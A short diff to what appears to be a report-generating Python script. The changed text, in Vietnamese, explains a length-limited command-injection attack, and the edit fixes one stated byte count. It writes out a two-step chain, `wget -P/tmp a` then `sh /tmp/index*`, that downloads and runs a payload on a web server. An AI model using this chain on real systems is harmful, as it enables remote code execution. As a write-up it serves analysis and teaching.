@@ -237,7 +237,7 @@ def main() -> int:
         "để gọi zif_system. Lệnh bị giới hạn 14 byte nên không thể vừa chỉ địa chỉ vừa chỉ "
         "đích ghi, và không thể ghi vào thư mục web. Vì vậy kẻ tấn công dùng hai lệnh "
         "ngắn: `wget -P/tmp a` (13 byte) tải payload vào /tmp của tiến trình worker, rồi "
-        "`sh /tmp/index*` (13 byte) thực thi nó; payload tự ghi kết quả ra webroot để đọc "
+        "`sh /tmp/index*` (14 byte) thực thi nó; payload tự ghi kết quả ra webroot để đọc "
         "lại qua HTTP. Tên host một ký tự `a` là bắt buộc: `wget -P/tmp 10.0.0.2` dài 20 "
         "byte và không vừa giới hạn.")
     add_code(doc, ev_web or "(chưa chạy)")
